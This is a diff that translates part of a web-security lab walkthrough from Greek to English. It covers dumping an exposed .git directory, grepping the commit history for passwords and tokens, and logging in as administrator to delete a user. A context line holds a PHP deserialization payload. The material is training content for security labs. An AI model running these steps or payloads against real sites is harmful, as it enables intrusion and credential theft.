@@ -400,34 +400,34 @@ O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"/home/carlos/morale.txt";}
 
 ### Information disclosure in version control history
 
-**Βήμα 1 — Βρες το εκτεθειμένο .git**
-Πήγαινε στο `/.git` του site και δες ότι ολόκληρος ο Git φάκελος είναι προσβάσιμος.
+**Step 1 — Find the exposed .git**
+Browse to `/.git` and confirm the whole Git directory is served.
 ```
 https://YOUR-LAB-ID.web-security-academy.net/.git/
 ```
 
-**Βήμα 2 — Κατέβασε/ανακατασκεύασε το repo τοπικά**
-Με git-dumper ανακατασκευάζεις τοπικά ολόκληρο το `.git` directory (objects, refs, κλπ).
+**Step 2 — Download / reconstruct the repo locally**
+git-dumper rebuilds the entire `.git` directory locally (objects, refs, etc.).
 ```
 git-dumper https://YOUR-LAB-ID.web-security-academy.net/.git/ ./dumped-repo
 ```
-Εναλλακτικά (official solution), απλό mirror με wget:
+Alternatively (official solution), a simple mirror with wget:
 ```
 wget -r https://YOUR-LAB-ID.web-security-academy.net/.git/
 ```
 
-**Βήμα 3 — Μπες μέσα και ψάξε το ιστορικό**
-Δες όλα τα commits (ακόμα κι αυτά που δεν υπάρχουν πια στο HEAD).
+**Step 3 — Go in and inspect the history**
+List all commits (including ones no longer in the current HEAD).
 ```
 cd dumped-repo
 git log --all --oneline
 ```
 
-**Βήμα 4 — Ψάξε για ευαίσθητα δεδομένα σε ΟΛΟ το ιστορικό**
-Το `-p` δείχνει το πλήρες diff κάθε commit — έτσι βλέπεις ό,τι προστέθηκε/αφαιρέθηκε ποτέ. Εδώ υπάρχει commit "Remove admin password from config" όπου ο hard-coded κωδικός φαίνεται ακόμα στο diff του `admin.conf`.
+**Step 4 — Search the whole history for sensitive data**
+`-p` shows the full diff of every commit, so you see anything ever added/removed. Here a commit "Remove admin password from config" still exposes the hard-coded password in the `admin.conf` diff.
 ```
 git log -p --all | grep -i "password\|secret\|api_key\|token"
 ```
-Μετά κάνε login ως administrator με τον leaked κωδικό και διέγραψε τον carlos.
+Then log in as administrator with the leaked password and delete carlos.
 
 ---
